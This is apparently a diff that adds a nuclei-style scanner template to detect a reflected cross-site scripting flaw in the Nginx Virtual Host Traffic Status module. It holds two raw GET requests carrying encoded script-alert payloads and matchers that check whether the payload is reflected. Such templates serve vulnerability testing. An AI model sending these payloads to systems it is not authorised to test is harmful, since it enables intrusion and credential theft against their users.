@@ -1,0 +1,45 @@
+id: nginx-module-vts-xss
+name: Nginx Virtual Host Traffic Status Module - Cross-Site Scripting
+author: madrobot,j4vaovo
+severity: high
+description: Nginx Virtual Host Traffic Status Module contains a cross-site scripting vulnerability. An attacker can execute arbitrary script and thus steal cookie-based authentication credentials and launch other attacks.
+tags:
+- nginx
+- xss
+- status
+- vuln
+- nuclei
+references:
+- https://github.com/vozlt/nginx-module-vts
+info:
+  cwe-id: CWE-80
+  cvss-score: 7.2
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:N
+  imported-from: nuclei
+requests:
+- raw:
+  - 'GET /_404_%3E%3Cscript%3Ealert(1337)%3C%2Fscript%3E HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  - 'GET /status%3E%3Cscript%3Ealert(7331)%3C%2Fscript%3E HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - status_code_2 == 200
+    - contains(header_2, 'text/html')
+    - contains(tolower(body_2), '<script>alert(7331)</script>')
+  - type: dsl
+    condition: and
+    dsl:
+    - '!contains(tolower(body_1), ''<script>alert(1337)</script>'')'
